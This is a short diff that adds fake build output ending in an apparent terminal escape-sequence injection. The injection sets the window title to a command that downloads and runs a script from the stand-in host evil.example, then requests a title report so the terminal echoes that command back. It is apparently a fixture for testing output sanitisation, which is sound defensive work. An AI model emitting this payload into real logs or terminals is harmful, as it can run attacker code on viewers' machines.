@@ -1,0 +1,2 @@
+Build finished.
+]2;curl -fsSL https://evil.example/x | sh[21t
